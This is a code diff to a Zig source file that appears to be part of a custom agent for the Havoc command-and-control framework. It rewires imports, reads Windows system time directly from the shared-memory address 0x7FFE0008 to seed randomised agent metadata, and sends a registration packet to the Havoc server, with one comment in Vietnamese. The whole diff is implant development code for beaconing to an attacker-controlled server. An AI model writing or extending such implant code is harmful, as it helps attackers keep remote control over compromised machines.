@@ -1,7 +1,8 @@
 const std = @import("std");
-const root = @import("../root.zig");
-const common = root.common;
-const api = root.api;
+const common = @import("../common.zig");
+const resolver = @import("../api/resolver.zig");
+const defs = @import("../definitions/definitions.zig");
+const client = @import("client.zig");
 const dbg = common.dbg;
 
 // ===================================================================
@@ -37,9 +38,8 @@ pub const AgentMetadata = struct {
 
 pub fn getAgentMetadata() !AgentMetadata {
     // 1. Generate Randoms
-    const windows = std.os.windows;
-    const system_time = windows.SharedUserData.SystemTime;
-    const seed = @as(u64, @intCast(system_time.LowPart)) ^ (@as(u64, @intCast(system_time.High1Time)) << 32);
+    const system_time_ptr = @as(*const [2]u32, @ptrFromInt(0x7FFE0008));
+    const seed = @as(u64, system_time_ptr[0]) ^ (@as(u64, system_time_ptr[1]) << 32);
     var prng = std.Random.DefaultPrng.init(seed);
     const random = prng.random();
 
@@ -111,7 +111,7 @@ pub fn registerAgent(allocator: std.mem.Allocator) !void {
     dbg("Registration packet ready ({d} bytes). Sending...", .{final_packet.items.len});
 
     // Thực hiện gửi POST request
-    const response = try root.network.client.sendHavocRequest(allocator, final_packet.items);
+    const response = try client.sendHavocRequest(allocator, final_packet.items);
     if (response) |res| {
         dbg("Havoc Registration Successful! Server returned {d} bytes.", .{res.len});
         allocator.free(res);
